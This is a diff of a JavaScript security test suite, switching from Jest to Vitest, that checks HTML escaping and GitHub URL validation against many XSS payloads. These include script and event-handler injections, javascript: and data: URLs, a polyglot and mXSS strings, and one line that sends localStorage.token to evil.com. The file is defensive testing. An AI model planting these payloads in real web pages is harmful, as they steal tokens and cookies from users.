@@ -2,13 +2,13 @@
  * Security tests for XSS prevention and URL validation
  */
 
-import { describe, it, expect } from '@jest/globals';
+import { describe, test, expect } from 'vitest';
 import { escapeHtml, unescapeHtml } from '../shared/sanitize.js';
 import { isValidGitHubUrl, isValidGitHubAuthUrl } from '../shared/security.js';
 
 describe('HTML Sanitization', () => {
   describe('escapeHtml', () => {
-    it('should escape HTML special characters', () => {
+    test('escapes HTML special characters', () => {
       expect(escapeHtml('<script>alert("xss")</script>')).toBe(
         '&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;'
       );
@@ -16,17 +16,17 @@ describe('HTML Sanitization', () => {
       expect(escapeHtml("It's a 'test'")).toBe('It&#039;s a &#039;test&#039;');
     });
 
-    it('should handle empty strings', () => {
+    test('handles empty strings', () => {
       expect(escapeHtml('')).toBe('');
     });
 
-    it('should handle non-string inputs', () => {
+    test('handles non-string inputs', () => {
       expect(escapeHtml(null)).toBe('');
       expect(escapeHtml(undefined)).toBe('');
       expect(escapeHtml(123)).toBe('');
     });
 
-    it('should prevent XSS in PR titles', () => {
+    test('prevents XSS in PR titles', () => {
       const maliciousTitles = [
         '<img src=x onerror=alert(1)>',
         '<script>fetch("evil.com?token="+localStorage.token)</script>',
@@ -46,23 +46,23 @@ describe('HTML Sanitization', () => {
       });
     });
 
-    it('should not modify safe text', () => {
+    test('does not modify safe text', () => {
       const safeText = 'Fix authentication bug in user login';
       expect(escapeHtml(safeText)).toBe(safeText);
     });
 
-    it('should escape all five critical HTML entities', () => {
+    test('escapes all five critical HTML entities', () => {
       const input = `& < > " '`;
       const expected = `&amp; &lt; &gt; &quot; &#039;`;
       expect(escapeHtml(input)).toBe(expected);
     });
 
-    it('should handle multiple occurrences of same character', () => {
+    test('handles multiple occurrences of same character', () => {
       expect(escapeHtml('<<<>>>')).toBe('&lt;&lt;&lt;&gt;&gt;&gt;');
       expect(escapeHtml('&&&')).toBe('&amp;&amp;&amp;');
     });
 
-    it('should preserve order in complex strings', () => {
+    test('preserves order in complex strings', () => {
       const input = 'a<b&c>d"e\'f';
       const expected = 'a&lt;b&amp;c&gt;d&quot;e&#039;f';
       expect(escapeHtml(input)).toBe(expected);
@@ -70,7 +70,7 @@ describe('HTML Sanitization', () => {
   });
 
   describe('unescapeHtml', () => {
-    it('should unescape HTML entities back to original characters', () => {
+    test('unescapes HTML entities back to original characters', () => {
       expect(unescapeHtml('&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;')).toBe(
         '<script>alert("xss")</script>'
       );
@@ -78,17 +78,17 @@ describe('HTML Sanitization', () => {
       expect(unescapeHtml('It&#039;s a &#039;test&#039;')).toBe("It's a 'test'");
     });
 
-    it('should handle empty strings', () => {
+    test('handles empty strings', () => {
       expect(unescapeHtml('')).toBe('');
     });
 
-    it('should handle non-string inputs', () => {
+    test('handles non-string inputs', () => {
       expect(unescapeHtml(null)).toBe('');
       expect(unescapeHtml(undefined)).toBe('');
       expect(unescapeHtml(123)).toBe('');
     });
 
-    it('should be inverse of escapeHtml', () => {
+    test('is inverse of escapeHtml', () => {
       const originalStrings = [
         '<script>alert(1)</script>',
         'Test & <test>',
@@ -104,23 +104,23 @@ describe('HTML Sanitization', () => {
       });
     });
 
-    it('should unescape all five critical HTML entities', () => {
+    test('unescapes all five critical HTML entities', () => {
       const input = `&amp; &lt; &gt; &quot; &#039;`;
       const expected = `& < > " '`;
       expect(unescapeHtml(input)).toBe(expected);
     });
 
-    it('should handle multiple occurrences of same entity', () => {
+    test('handles multiple occurrences of same entity', () => {
       expect(unescapeHtml('&lt;&lt;&lt;&gt;&gt;&gt;')).toBe('<<<>>>');
       expect(unescapeHtml('&amp;&amp;&amp;')).toBe('&&&');
     });
 
-    it('should not modify strings without entities', () => {
+    test('does not modify strings without entities', () => {
       const safeText = 'This is normal text';
       expect(unescapeHtml(safeText)).toBe(safeText);
     });
 
-    it('should handle partial entities correctly', () => {
+    test('handles partial entities', () => {
       // Entities must be complete to be unescaped
       expect(unescapeHtml('&lt test &gt')).toBe('&lt test &gt');
     });
@@ -129,12 +129,12 @@ describe('HTML Sanitization', () => {
 
 describe('GitHub URL Validation', () => {
   describe('isValidGitHubAuthUrl', () => {
-    it('allows the expected GitHub device flow URLs', () => {
+    test('allows the expected GitHub device flow URLs', () => {
       expect(isValidGitHubAuthUrl('https://github.com/login/device')).toBe(true);
       expect(isValidGitHubAuthUrl('https://github.com/login/device?user_code=ABCD-EFGH')).toBe(true);
     });
 
-    it('rejects unexpected hosts or paths', () => {
+    test('rejects unexpected hosts or paths', () => {
       expect(isValidGitHubAuthUrl('https://gist.github.com/login/device')).toBe(false);
       expect(isValidGitHubAuthUrl('https://github.com/settings/applications')).toBe(false);
       expect(isValidGitHubAuthUrl('javascript:alert(1)')).toBe(false);
@@ -144,7 +144,7 @@ describe('GitHub URL Validation', () => {
 
 describe('URL Validation', () => {
   describe('isValidGitHubUrl', () => {
-    it('should accept valid GitHub URLs', () => {
+    test('accepts valid GitHub URLs', () => {
       const validUrls = [
         'https://github.com/owner/repo',
         'https://github.com/owner/repo/pull/123',
@@ -157,24 +157,24 @@ describe('URL Validation', () => {
       });
     });
 
-    it('should reject non-HTTPS URLs', () => {
+    test('rejects non-HTTPS URLs', () => {
       expect(isValidGitHubUrl('http://github.com/owner/repo')).toBe(false);
     });
 
-    it('should reject javascript: URLs', () => {
+    test('rejects javascript: URLs', () => {
       expect(isValidGitHubUrl('javascript:alert(1)')).toBe(false);
     });
 
-    it('should reject data: URLs', () => {
+    test('rejects data: URLs', () => {
       expect(isValidGitHubUrl('data:text/html,<script>alert(1)</script>')).toBe(false);
     });
 
-    it('should reject non-GitHub domains', () => {
+    test('rejects non-GitHub domains', () => {
       expect(isValidGitHubUrl('https://evil.com')).toBe(false);
       expect(isValidGitHubUrl('https://github.evil.com')).toBe(false);
     });
 
-    it('should handle invalid URLs', () => {
+    test('handles invalid URLs', () => {
       expect(isValidGitHubUrl('not a url')).toBe(false);
       expect(isValidGitHubUrl(null)).toBe(false);
       expect(isValidGitHubUrl(undefined)).toBe(false);
@@ -183,18 +183,18 @@ describe('URL Validation', () => {
 });
 
 describe('XSS Attack Scenarios', () => {
-  it('should prevent javascript: URL injection', () => {
+  test('prevents javascript: URL injection', () => {
     expect(isValidGitHubUrl('javascript:alert(document.cookie)')).toBe(false);
     expect(isValidGitHubUrl('javascript:void(0)')).toBe(false);
     expect(isValidGitHubUrl('JAVASCRIPT:alert(1)')).toBe(false);
   });
 
-  it('should prevent data: URL injection', () => {
+  test('prevents data: URL injection', () => {
     expect(isValidGitHubUrl('data:text/html,<script>alert(1)</script>')).toBe(false);
     expect(isValidGitHubUrl('data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==')).toBe(false);
   });
 
-  it('should prevent XSS through event handlers in text', () => {
+  test('prevents XSS through event handlers in text', () => {
     const attacks = [
       '<img src=x onerror=alert(1)>',
       '<svg onload=alert(1)>',
@@ -217,7 +217,7 @@ describe('XSS Attack Scenarios', () => {
     });
   });
 
-  it('should prevent style-based XSS', () => {
+  test('prevents style-based XSS', () => {
     const attacks = [
       '<style>body{background:url("javascript:alert(1)")}</style>',
       '<div style="background:url(\'javascript:alert(1)\')">',
@@ -232,7 +232,7 @@ describe('XSS Attack Scenarios', () => {
     });
   });
 
-  it('should prevent encoded script injection', () => {
+  test('prevents encoded script injection', () => {
     const attacks = [
       '&#60;script&#62;alert(1)&#60;/script&#62;',
       '&lt;script&gt;alert(1)&lt;/script&gt;',
@@ -246,7 +246,7 @@ describe('XSS Attack Scenarios', () => {
     });
   });
 
-  it('should handle null byte injection attempts', () => {
+  test('handles null byte injection attempts', () => {
     const nullByteAttack = 'normal\x00<script>alert(1)</script>';
     const sanitized = escapeHtml(nullByteAttack);
 
@@ -254,7 +254,7 @@ describe('XSS Attack Scenarios', () => {
     expect(sanitized).toContain('&lt;script&gt;');
   });
 
-  it('should handle Unicode homograph attacks in URLs', () => {
+  test('handles Unicode homograph attacks in URLs', () => {
     // Using lookalike characters
     const homographAttacks = [
       'https://gitһub.com/repo', // Cyrillic 'һ' instead of 'h'
@@ -266,7 +266,7 @@ describe('XSS Attack Scenarios', () => {
     });
   });
 
-  it('should handle deeply nested XSS attempts', () => {
+  test('handles deeply nested XSS attempts', () => {
     const nested = '<div><div><div><script>alert(1)</script></div></div></div>';
     const sanitized = escapeHtml(nested);
 
@@ -276,7 +276,7 @@ describe('XSS Attack Scenarios', () => {
     expect(sanitized).toContain('&lt;script&gt;');
   });
 
-  it('should prevent polyglot XSS payloads', () => {
+  test('prevents polyglot XSS payloads', () => {
     const polyglot =
       "javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert(1)//'>";
     const sanitized = escapeHtml(polyglot);
@@ -292,7 +292,7 @@ describe('XSS Attack Scenarios', () => {
     expect(sanitized).toContain('&quot;');
   });
 
-  it('should handle CRLF injection attempts', () => {
+  test('handles CRLF injection attempts', () => {
     const crlfAttack = 'normal\r\n<script>alert(1)</script>';
     const sanitized = escapeHtml(crlfAttack);
 
@@ -300,7 +300,7 @@ describe('XSS Attack Scenarios', () => {
     expect(sanitized).toContain('&lt;script&gt;');
   });
 
-  it('should prevent mutation XSS (mXSS)', () => {
+  test('prevents mutation XSS (mXSS)', () => {
     const mxssPayloads = [
       '<noscript><p title="</noscript><img src=x onerror=alert(1)>">',
       '<form><math><mtext></form><form><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=x>">',
